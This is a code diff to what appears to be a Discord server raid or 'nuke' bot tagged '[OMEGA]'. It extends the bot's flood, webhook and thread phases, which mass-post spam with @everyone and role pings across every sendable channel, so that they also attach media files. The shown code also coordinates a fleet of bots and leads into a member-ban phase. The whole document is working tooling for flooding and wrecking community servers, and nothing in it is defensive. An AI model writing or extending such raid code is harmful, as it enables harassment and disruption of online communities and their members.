@@ -33,6 +33,7 @@ from core import (
     render,
     sendable_text_channels,
 )
+import media
 from settings import TOKEN, ban_member, load_config, load_guild_icon
 
 TAG = "[OMEGA]"
@@ -412,7 +413,11 @@ async def phase_flood(guild: discord.Guild) -> dict:
     channels = sendable_text_channels(guild)
     if not channels or not CHANNEL_POOL:
         return {"channels": 0, "messages": 0}
-    sent = pings = failed = 0
+    every = media.attach_every()
+    await media.load_pool()
+    log(TAG, f"flood media: one file every {every} send(s) · {media.available()} ready")
+    sent = pings = files = failed = 0
+    attempts = 0
     mentions = discord.AllowedMentions(everyone=True, roles=True, users=True)
     started = time.perf_counter()
     stop = asyncio.Event()
@@ -432,16 +437,31 @@ async def phase_flood(guild: discord.Guild) -> dict:
             )
 
     async def blast(channel: discord.TextChannel) -> None:
-        nonlocal sent, pings, failed
+        nonlocal sent, pings, files, failed, attempts
         body = pick(CHANNEL_POOL)
-        message = await call(
-            lambda: channel.send(body, allowed_mentions=mentions),
-            label=TAG,
-        )
+        # One file every `attach_every` sends, cycle through the pool. The File
+        # is built inside the callable because a retry needs a fresh one: a
+        # File whose fp has been read once cannot be re-sent.
+        wants_file = every > 0 and media.available() > 0 and attempts % every == 0
+        attempts += 1
+        if wants_file:
+            message = await call(
+                lambda: channel.send(
+                    body, file=media.next_file(), allowed_mentions=mentions
+                ),
+                label=TAG,
+            )
+        else:
+            message = await call(
+                lambda: channel.send(body, allowed_mentions=mentions),
+                label=TAG,
+            )
         if message is FAILED:
             failed += 1
             return
         sent += 1
+        if wants_file:
+            files += 1
         if "@everyone" in body or "@here" in body:
             pings += 1
             THROUGHPUT.record("ping")
@@ -471,6 +491,7 @@ async def phase_flood(guild: discord.Guild) -> dict:
         "channels": len(channels),
         "messages": sent,
         "pings": pings,
+        "files": files,
         "failed": failed,
         "msg_per_s": round(sent / elapsed, 1),
     }
@@ -490,10 +511,14 @@ async def phase_webhooks(guild: discord.Guild) -> dict:
         index for index in range(WEBHOOK_COUNT) if BOT_COUNT <= 1 or index % BOT_COUNT == BOT_INDEX
     ]
     targets = [channels[index % len(channels)] for index in slots]
-    created = sent = 0
+    every = media.attach_every()
+    await media.load_pool()
+    log(TAG, f"webhook media: one file every {every} send(s) · {media.available()} ready")
+    created = sent = files = 0
+    attempts = 0
 
     async def one(channel: discord.TextChannel) -> None:
-        nonlocal created, sent
+        nonlocal created, sent, files, attempts
         hook = await call(
             lambda: channel.create_webhook(name=render(WEBHOOK_NAME)[:80], reason=REASON),
             label=TAG,
@@ -502,16 +527,36 @@ async def phase_webhooks(guild: discord.Guild) -> dict:
             return
         created += 1
         for _ in range(WEBHOOK_BURST):
-            result = await call(
-                lambda: hook.send(
-                    content=pick(WEBHOOK_POOL),
-                    username=render(WEBHOOK_NAME)[:80],
-                    allowed_mentions=discord.AllowedMentions(everyone=True, roles=True, users=True),
-                ),
-                label=TAG,
-            )
+            attach = every > 0 and media.available() > 0 and attempts % every == 0
+            attempts += 1
+            body = pick(WEBHOOK_POOL)
+            if attach:
+                result = await call(
+                    lambda: hook.send(
+                        content=body,
+                        username=render(WEBHOOK_NAME)[:80],
+                        file=media.next_file(),
+                        allowed_mentions=discord.AllowedMentions(
+                            everyone=True, roles=True, users=True
+                        ),
+                    ),
+                    label=TAG,
+                )
+            else:
+                result = await call(
+                    lambda: hook.send(
+                        content=body,
+                        username=render(WEBHOOK_NAME)[:80],
+                        allowed_mentions=discord.AllowedMentions(
+                            everyone=True, roles=True, users=True
+                        ),
+                    ),
+                    label=TAG,
+                )
             if result is not FAILED:
                 sent += 1
+                if attach:
+                    files += 1
         await call(lambda: hook.delete(reason=REASON), label=TAG)
 
     await bounded_map(
@@ -528,7 +573,7 @@ async def phase_webhooks(guild: discord.Guild) -> dict:
             label=f"{TAG} webhook-clean",
             progress_every=0,
         )
-    return {"webhooks": created, "messages": sent}
+    return {"webhooks": created, "messages": sent, "files": files}
 
 
 async def phase_threads(guild: discord.Guild) -> dict:
@@ -542,8 +587,12 @@ async def phase_threads(guild: discord.Guild) -> dict:
     # a 300-channel guild would otherwise ask for 600 threads. Spend a small
     # fleet-wide budget instead, sequentially, and stop early on a cold streak.
     budget = [index for index in range(THREAD_BUDGET)][BOT_INDEX::BOT_COUNT]
-    created = 0
+    every = media.attach_every()
+    await media.load_pool()
+    log(TAG, f"thread media: one file every {every} send(s) · {media.available()} ready")
+    created = files = 0
     streak = 0
+    attempts = 0
 
     for slot in budget:
         channel = channels[slot % len(channels)]
@@ -564,14 +613,28 @@ async def phase_threads(guild: discord.Guild) -> dict:
             continue
         streak = 0
         created += 1
-        await call(
-            lambda: thread.send(
-                pick(CHANNEL_POOL),
-                allowed_mentions=discord.AllowedMentions(everyone=True, roles=True, users=True),
-            ),
-            label=TAG,
-        )
-    return {"threads": created, "budget": len(budget)}
+        wants_file = every > 0 and media.available() > 0 and attempts % every == 0
+        attempts += 1
+        if wants_file:
+            sent = await call(
+                lambda: thread.send(
+                    pick(CHANNEL_POOL),
+                    file=media.next_file(),
+                    allowed_mentions=discord.AllowedMentions(everyone=True, roles=True, users=True),
+                ),
+                label=TAG,
+            )
+        else:
+            sent = await call(
+                lambda: thread.send(
+                    pick(CHANNEL_POOL),
+                    allowed_mentions=discord.AllowedMentions(everyone=True, roles=True, users=True),
+                ),
+                label=TAG,
+            )
+        if sent is not FAILED and wants_file:
+            files += 1
+    return {"threads": created, "budget": len(budget), "files": files}
 
 
 async def phase_ban(guild: discord.Guild) -> dict:
